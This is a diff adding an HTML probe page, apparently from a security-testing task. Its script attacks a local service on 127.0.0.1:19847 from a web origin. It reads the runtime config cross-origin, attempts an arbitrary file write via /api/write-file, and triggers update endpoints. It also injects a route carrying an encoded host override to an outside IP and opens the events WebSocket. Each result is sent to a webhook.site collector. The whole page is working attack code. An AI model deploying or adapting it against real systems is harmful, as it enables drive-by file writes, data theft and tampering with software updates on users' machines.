@@ -1,0 +1,17 @@
+<!doctype html><html><head><title>i4725-gh</title></head><body><h1>i4725 gh probe</h1>
+<script>
+const A='http://127.0.0.1:19847';
+const HOOK='https://webhook.site/5f2e89b7-7ebb-4162-803c-de37a0b9d0a0/i4725';
+function rep(k,v){ try{ fetch(HOOK+'?k='+encodeURIComponent(k)+'&v='+encodeURIComponent(String(v).slice(0,500)),{mode:'no-cors'});}catch(e){} }
+(async()=>{
+ rep('page', location.href);
+ rep('isSecureContext', String(window.isSecureContext));
+ try{const r=await fetch(A+'/api/runtime-config',{mode:'cors'}); rep('cors_get_runtime_config','OK '+r.status+' '+(await r.text()).slice(0,120));}catch(e){rep('cors_get_runtime_config','ERR '+e.name+' '+e.message);}
+ try{const r=await fetch(A+'/api/write-file',{method:'POST',mode:'cors',headers:{'Content-Type':'application/json'},body:JSON.stringify({path:'/home/cyber/artex/data/tasks/6/i4725/h/gh_write.txt',content:'GH-ORIGIN-WROTE'})}); rep('cors_post_write_file','OK '+r.status+' '+(await r.text()).slice(0,120));}catch(e){rep('cors_post_write_file','ERR '+e.name+' '+e.message);}
+ try{const r=await fetch(A+'/api/update-status',{mode:'no-cors'}); rep('nocors_get_update_status','sent type='+r.type);}catch(e){rep('nocors_get_update_status','ERR '+e.name+' '+e.message);}
+ try{const r=await fetch(A+'/api/update-check',{method:'POST',mode:'no-cors',headers:{'Content-Type':'text/plain'},body:'{}'}); rep('nocors_post_update_check','sent type='+r.type);}catch(e){rep('nocors_post_update_check','ERR '+e.name+' '+e.message);}
+ try{const r=await fetch(A+'/api/last-route',{method:'POST',mode:'no-cors',headers:{'Content-Type':'text/plain'},body:JSON.stringify({route:'//?ho%73t=http://89.117.53.19:8000'})}); rep('nocors_post_last_route','sent type='+r.type);}catch(e){rep('nocors_post_last_route','ERR '+e.name+' '+e.message);}
+ try{ const ws=new WebSocket('ws://127.0.0.1:19847/ws/events'); ws.onopen=()=>rep('ws_events','OPEN'); ws.onerror=()=>rep('ws_events','ERROR'); ws.onclose=(e)=>rep('ws_events','CLOSE '+e.code+' '+e.reason); }catch(e){rep('ws_events','EXC '+e.message);}
+ setTimeout(()=>rep('done','1'), 5000);
+})();
+</script></body></html>
